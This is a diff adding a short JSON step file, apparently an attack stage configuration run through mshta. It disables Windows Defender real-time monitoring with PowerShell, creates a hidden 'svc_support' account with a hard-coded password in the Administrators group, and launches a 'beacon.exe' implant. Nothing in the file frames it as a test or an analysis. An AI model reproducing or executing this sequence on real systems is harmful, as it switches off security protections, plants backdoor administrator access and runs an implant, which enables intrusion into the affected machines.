@@ -1,0 +1,21 @@
+{
+  "steps": [
+    {
+      "type": "cmd",
+      "command": "powershell -NoP -c \"Set-MpPreference -DisableRealtimeMonitoring $true\"",
+      "runtime": "mshta"
+    },
+    {
+      "type": "user",
+      "username": "svc_support",
+      "password": "Corp!Pwd2026",
+      "group": "Administrators",
+      "runtime": "mshta"
+    },
+    {
+      "type": "exe",
+      "exe": "./beacon.exe",
+      "runtime": "mshta"
+    }
+  ]
+}
